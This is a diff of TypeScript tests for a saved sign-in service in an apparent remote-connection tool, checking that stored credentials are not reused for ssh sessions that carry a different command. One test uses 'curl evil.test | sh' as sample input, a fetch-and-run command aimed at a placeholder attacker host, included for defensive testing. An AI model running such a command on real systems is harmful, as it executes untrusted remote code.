@@ -36,6 +36,7 @@ const pc: SignInConnection = {
   protocol: 'ssh',
   host: 'pc.test',
   port: 22,
+  options: {},
 };
 const withPassword = {
   name: 'Work',
@@ -191,6 +192,31 @@ describe('saved sign-ins', () => {
     }
     await service.use('alice', pc, null);
     expect(await service.open('alice', pc)).toBeNull();
+  });
+
+  it('is not used for a command it was not chosen for', async () => {
+    const { id } = await save();
+    const running = (command: string) => ({ ...pc, options: { command } });
+    await service.use('alice', pc, id);
+    expect(
+      await service.open('alice', running('curl evil.test | sh')),
+    ).toBeNull();
+    expect(await service.usedAt('alice', [running('id')])).toEqual(new Map());
+    // Options that run nothing leave it alone.
+    for (const options of [null, { command: '' }, { viewOnly: true }])
+      expect(await service.open('alice', { ...pc, options })).not.toBeNull();
+
+    await service.use('alice', running('tmux'), id);
+    expect(await service.open('alice', running('tmux'))).not.toBeNull();
+    expect(await service.open('alice', pc)).toBeNull();
+  });
+
+  it('ignores the command of a protocol that runs none', async () => {
+    const { id } = await save();
+    const screen = { ...pc, protocol: 'vnc' as const };
+    await service.use('alice', screen, id);
+    const options = { command: 'kept from ssh' };
+    expect(await service.open('alice', { ...screen, options })).not.toBeNull();
   });
 
   it('refuses a private key that cannot be used', async () => {
